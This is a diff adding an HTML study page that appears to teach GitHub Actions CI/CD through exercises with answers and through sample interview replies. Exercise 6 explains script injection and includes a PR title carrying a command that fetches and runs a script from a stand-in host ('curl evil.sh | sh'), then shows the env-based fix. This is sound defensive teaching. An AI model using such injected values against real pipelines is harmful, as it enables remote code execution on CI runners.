+    <p><code>ls</code> fails: there is no <code>dist</code>. <code>publish</code> is a new machine with an empty workspace. <code>needs</code> only orders the jobs. Upload <code>dist</code> in <code>build</code> and download it in <code>publish</code> (exercise 5).</p>
+   </div></details></div>
+
+  <div class="ex"><h4>3. A PR from a fork</h4>
+   <p>A contributor forks the repo and opens a PR. The workflow is on <code>pull_request</code>, and its test step reads <code>secrets.PAYMENT_TEST_KEY</code>. What do the tests see?</p>
+   <details class="ans"><summary>Show answer</summary><div>
+    <p>An empty string. Secrets aren't passed to fork PR runs, and the token is read-only. Make those tests skip or use a fake when the key is missing. Don't switch to <code>pull_request_target</code> to "fix" it.</p>
+   </div></details></div>
+
+  <h3>Fix it</h3>
+  <div class="ex"><h4>4. Deploys from pull requests</h4>
+<pre><code class="language-yaml">on: [push, pull_request]
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: pytest
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: ./deploy.sh</code></pre>
+   <details class="ans"><summary>Show answer</summary><div>
+    <p>Three problems: <code>deploy</code> doesn't wait for tests, it runs on PRs and every branch, and overlapping deploys can race. (Also, pytest is never installed.)</p>
+<pre><code class="language-yaml">on:
+  pull_request:
+  push:
+    branches: [main]
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - uses: actions/setup-python@v7
+        with: { python-version: "3.14" }
+      - run: pip install -r requirements.txt pytest
+      - run: pytest
+  deploy:
+    needs: test
+    if: github.event_name == 'push' &amp;&amp; github.ref == 'refs/heads/main'
+    concurrency: { group: deploy-production }
+    environment: production
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: ./deploy.sh</code></pre>
+   </div></details></div>
+
+  <div class="ex"><h4>5. Pass the build between jobs</h4>
+   <p>Fix the workflow from exercise 2.</p>
+   <details class="ans"><summary>Show answer</summary><div>
+<pre><code class="language-yaml">jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: npm ci &amp;&amp; npm run build
+      - uses: actions/upload-artifact@v7
+        with: { name: web-dist, path: dist }
+  publish:
+    needs: build
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v8
+        with: { name: web-dist, path: dist }
+      - run: ls dist</code></pre>
+    <p>Build once, then deploy that exact output. Rebuilding in the deploy job can ship something you never tested.</p>
+   </div></details></div>
+
+  <div class="ex"><h4>6. The title that runs commands</h4>
+<pre><code class="language-yaml">      - run: echo "Checking ${{ github.event.pull_request.title }}"</code></pre>
+   <details class="ans"><summary>Show answer</summary><div>
+    <p>The expression is substituted into the script text first, so a title containing <code>"; curl evil.sh | sh; "</code> becomes real commands. Pass it as data:</p>
+<pre><code class="language-yaml">      - env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: echo "Checking $TITLE"</code></pre>
+   </div></details></div>
+
+  <h3>Build it</h3>
+  <div class="ex"><h4>7. A tiny pipeline runner</h4>
+   <p>Write <code>run(needs, failing)</code> that visits jobs in dependency order and marks each as <code>success</code>, <code>failure</code> or <code>skipped</code>.</p>
+   <details class="ans"><summary>Show answer</summary><div>
+<pre><code class="language-python">from graphlib import TopologicalSorter
+
+def run(needs, failing):
+    status = {}
+    for job in TopologicalSorter(needs).static_order():
+        if any(status[dep] != "success" for dep in needs.get(job, [])):
+            status[job] = "skipped"
+        elif job in failing:
+            status[job] = "failure"
+        else:
+            status[job] = "success"
+    return status
+
+needs = {"lint": [], "test": [], "build": ["lint", "test"], "deploy": ["build"]}
+for job, result in sorted(run(needs, {"test"}).items()):
+    print(job, result)</code></pre>
+<pre class="out">build skipped
+deploy skipped
+lint success
+test failure</pre>
+    <p><code>static_order</code> guarantees dependencies come first, so one pass is enough. A cycle raises <code>graphlib.CycleError</code>.</p>
+   </div></details></div>
+
+  <div class="ex"><h4>8. Add an end-to-end job</h4>
+   <p>Add a Playwright job that runs after <code>web-tests</code> and keeps its report even when tests fail.</p>
+   <details class="ans"><summary>Show answer</summary><div>
+<pre><code class="language-yaml">  e2e:
+    needs: web-tests
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    defaults:
+      run: { working-directory: frontend }
+    steps:
+      - uses: actions/checkout@v7
+      - uses: actions/setup-node@v7
+        with: { node-version: 24 }
+      - run: npm ci
+      - run: npx playwright install --with-deps
+      - run: npx playwright test
+      - uses: actions/upload-artifact@v7
+        if: ${{ !cancelled() }}
+        with:
+          name: playwright-report
+          path: frontend/playwright-report</code></pre>
+    <p>This assumes <code>playwright.config</code> starts the app with its <code>webServer</code> option. The timeout stops a hung browser from holding a runner for hours.</p>
+   </div></details></div>
+ </section>
+
+ <section>
+  <h2 data-short="Interview">Interview questions</h2>
+  <div class="qa"><h4>Difference between continuous delivery and continuous deployment?</h4>
+   <div class="say"><b>Say this:</b> "Both build and test every change automatically and keep main releasable. With delivery, going to production is a manual decision, usually one click. With deployment, anything that passes goes out on its own, which needs good tests, monitoring and fast rollback."</div></div>
+  <div class="qa"><h4>Walk me through your pipeline.</h4>
+   <div class="say"><b>Say this:</b> "On a pull request, backend and frontend jobs run in parallel: lint, type check, tests and a build, and both are required to merge. After the merge we build an image tagged with the commit SHA, push it, and roll it out, with OIDC for cloud access. If something breaks we redeploy the previous tag."</div>
+   <p class="fu"><b>Follow-up:</b> "How would you make it faster?" Cache dependencies, run independent jobs in parallel, shard slow tests, and measure which step is slow before changing anything.</p></div>
+  <div class="qa"><h4>How do you handle secrets in CI?</h4>
+   <div class="say"><b>Say this:</b> "Nothing secret in the repo. Secrets live in GitHub, scoped to an environment so only the deploy job sees them. For cloud access I prefer OIDC, so there's no long-lived key at all, and the role only trusts that repo and environment."</div>
+   <p class="fu"><b>Follow-up:</b> "A secret got printed in a log." Rotate it first, then delete the log and find out how it got there.</p></div>
+  <div class="qa"><h4>A bad release is in production. What do you do?</h4>
+   <div class="say"><b>Say this:</b> "Restore service first: roll back to the last good build or turn off the feature flag, then debug. I'd check whether the release included a database migration, because old code must still work with the new schema. Afterwards we add the test or check that would have caught it."</div></div>
+  <div class="qa"><h4>Rolling, blue-green and canary?</h4>
+   <div class="say"><b>Say this:</b> "Rolling replaces instances a few at a time. Blue-green runs a full second copy and switches traffic in one move, so switching back is instant but you pay for both for a while. Canary sends a small share of traffic to the new version and widens it only if errors and latency stay healthy."</div></div>
+ </section>
+ <aside class="ask"><b>Missing something, or spotted a mistake?</b> <a href="https://forms.gle/eSCR5EKRYJ2NFTyT8" target="_blank" rel="noopener">Request a topic or report it →</a></aside>
+<div class="pager"></div>
+</article>
+<footer class="foot"><span>Study hub · free full-stack interview prep</span><nav aria-label="Site"><a href="/about">About</a><a href="/privacy">Privacy</a><a href="/contact">Contact</a><a href="https://forms.gle/eSCR5EKRYJ2NFTyT8" target="_blank" rel="noopener">Request a topic</a><a href="https://github.com/hc011/js-react-study-hub" rel="noopener">GitHub</a></nav></footer>
+</main>
+</div>
+
+<button class="edfab" id="edOpen" aria-label="Open the code editor and notes">{ } Editor</button>
+<aside class="ed" id="ed" hidden aria-label="Code editor and notes">
+ <div class="edhead">
+  <div class="edtabs" role="tablist"><button role="tab" id="tabCode" aria-selected="true">Code</button><button role="tab" id="tabNotes" aria-selected="false">Notes</button></div>
+  <div class="edwho"><b id="edTopic">General</b><small id="edSave">Saved automatically</small></div>
+  <button class="edx" id="edClose" aria-label="Close the editor">✕</button>
+ </div>
+ <div class="edpane" id="paneCode">
+  <div class="edbar"><button id="edRun" class="primary">▶ Run</button><select id="edLang" aria-label="Language"><option value="js">JavaScript</option><option value="ts">TypeScript</option><option value="jsx">React (JSX)</option><option value="tsx">React (TSX)</option><option value="py">Python</option><option value="sql">SQL (Postgres)</option></select><span class="kbd">Ctrl + Enter</span><button id="edClearOut">Clear output</button><button id="edWipe">Clear code</button></div>
+  <div class="edcm" id="edCM"><textarea id="edText" spellcheck="false" autocapitalize="off" autocomplete="off" aria-label="Code"></textarea></div>
+  <div class="edprev" id="edPrev" hidden></div>
+  <div class="edout" id="edOut" aria-live="polite"><div class="info">Output shows here. Pick a language above: JavaScript, TypeScript, React (with a live preview), Python or SQL (a real Postgres). Everything runs in your browser; Python, Postgres and React load on their first run.</div></div>
+ </div>
+ <div class="edpane" id="paneNotes" hidden>
+  <div class="notehint">Notes for this topic: terms you couldn't explain, mistakes you made, things to revise.</div>
+  <textarea id="edNotes" aria-label="Notes"></textarea>
+ </div>
+</aside>
+<div id="tip" role="tooltip" hidden><b></b><span></span></div>
+
+<script>window.Prism = window.Prism || {}; window.Prism.manual = true;</script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/plugins/autoloader/prism-autoloader.min.js"></script>
+<script>try { Prism.plugins.autoloader.languages_path = "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/"; } catch (e) {}</script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/codemirror.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/mode/javascript/javascript.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/mode/python/python.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/mode/xml/xml.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/mode/jsx/jsx.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/mode/sql/sql.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/addon/edit/closebrackets.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/addon/edit/matchbrackets.min.js"></script>
+<script src="/app.js"></script>
+</body>
+</html>
